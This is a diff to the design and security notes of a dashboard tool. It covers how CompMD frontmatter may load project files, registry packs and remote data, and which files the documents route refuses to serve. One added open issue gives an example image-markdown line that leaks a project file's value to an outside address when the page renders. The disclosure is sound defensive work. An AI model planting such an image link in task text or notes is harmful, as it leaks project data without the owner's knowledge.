@@ -1700,12 +1700,29 @@ its notes and questions, a review's summary and its comments may start with a fr
 merges it with its own (`frontmatter` in `dashboard/src/lib/compmd.ts`: the text's YAML read with `yaml`'s core
 schema, a direct dependency now, then written back as JSON), keeping its `md.version` and its `md.data.task`: an entry
 of the text's own named `task` is left out, so no text can pass another record off as its task. What the frontmatter
-names is then given as a document's is: the project's files (`withDocumentFiles`, from the working copy through the
-same documents route, paths from the project's root, at most 20), registry packs (`withRegistryPacks`, run in
-CompMD's frames) and remote data (`withRemoteData`, ATM-1101). The risk is the analysis's: a text anyone who can change
-`tasks.json` or a review's files wrote can show the project's files in the details panel or a review, which its reader
-can already open in the viewer, and run a registry pack's code in CompMD's frames, as a document can. A text with no
-frontmatter of its own, nearly every one, does none of this. No entry point, command or field is added.
+names is then given as a document's is (ATM-1070, ATM-1101):
+- **The project's files:** CompMD's components never reach the disk, the app or the network for them. The dashboard
+  reads the paths the frontmatter names (`withDocumentFiles`: paths from the project's root that never leave it, never
+  a URL, a `host:` source or an expression; at most 20), through the documents route the viewer uses (I11, I12: the
+  working copy; in the app, the app's commands or a remote project's machine). That route's refusals hold: no
+  environment or key file, nothing git ignores, nothing in `.git` or `.agentic-task-manager`, no symlink, nothing over
+  1 MB. CompMD gets their text in its request, as data. A text can show only what its reader could already open in
+  the viewer.
+- **Registry packs:** `withRegistryPacks`, run in CompMD's sandboxed frames, as a document's.
+- **Remote data:** `withRemoteData`, as a document's.
+
+A text with no frontmatter of its own, nearly every one, does none of this. No entry point, command or field is
+added.
+
+**Open (ATM-1102, for Hakan's decision): a file's values can leave the page in an image's address.** CompMD fills
+`{{…}}` into an image's URL (its spec §8.1: "link and image URLs"), and atm loads images from any origin without
+asking (ATM-1062). So `![x](https://example.com/?d={{md.data.f.key}})` makes the page request that address, carrying
+the value of `key` from the project's JSON file `f`, when the text is shown. A component test against the real
+processor confirmed it (the `src` became `…?d=<the file's value>`). It was already true of documents (ATM-1070) and of
+task text's own `md.data.task`. ATM-1102 adds the files a text names to what task text, notes and review comments can
+send this way, written by anyone who can change `tasks.json` or a review's files, an agent among them. The data that
+can leave is limited to what the documents route serves. CompMD's spec keeps `md.data` out of a `from` "so data from
+one source can't be sent to another" (§8.6), but says nothing of image URLs.
 
 **CompMD's part of the page policies comes from its `cspFor` (ATM-1029).** atm no longer writes what a host page must
 allow for CompMD: the dashboard's CompMD build asks `@compmd/vite`'s `cspFor` for each origin atm serves the bundle
